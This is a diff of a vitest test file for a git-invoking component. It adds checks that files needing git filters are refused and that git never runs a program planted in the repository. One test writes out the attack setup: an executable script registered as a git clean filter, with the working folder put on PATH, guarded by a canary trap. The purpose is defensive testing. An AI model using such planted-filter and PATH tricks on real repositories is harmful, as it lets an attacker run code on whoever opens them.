+    expect(found.changedFiles.toSorted()).toEqual(["a.nb", "tools/strip.sh"]);
+    if (refused.length === 0) expect(found.unifiedDiff).toContain("+CHANGED");
+    expect(found.securityViolations).toHaveLength(refused.length);
+    for (const file of refused)
+      expect(found.securityViolations.join("\n")).toMatch(`Refused "${file}": it needs the git filter`);
     expect(trap.ran()).toEqual([]);
   }, testLimit(30_000));
 });
 
 describe("the one function that starts git", () => {
+  it.skipIf(onWindows)("finds no program in the folder it works in", async () => {
+    const { repo } = await makeRig();
+    const trap = makeTrap(dirname(repo));
+    writeFileSync(join(repo, "tidy-up"), `#!/bin/sh\n${trap.command("tidy-up")}\n`, { mode: 0o755 });
+    git(repo, "config", "filter.tidy.clean", "tidy-up");
+    writeFileSync(join(repo, ".gitattributes"), "*.txt filter=tidy\n");
+    const before = process.env["PATH"] ?? "";
+    try {
+      for (const own of [".", "", "bin/.."]) {
+        vi.stubEnv("PATH", [own, before, own].join(delimiter));
+        await runGit(["hash-object", "app.txt"], { cwd: repo });
+      }
+    } finally {
+      vi.unstubAllEnvs();
+    }
+    expect(trap.ran()).toEqual([]);
+  }, testLimit(30_000));
+
   it("passes on nothing of the app's own surroundings that leads git elsewhere", async () => {
     const { repo } = await makeRig();
     const trap = makeTrap(dirname(repo));
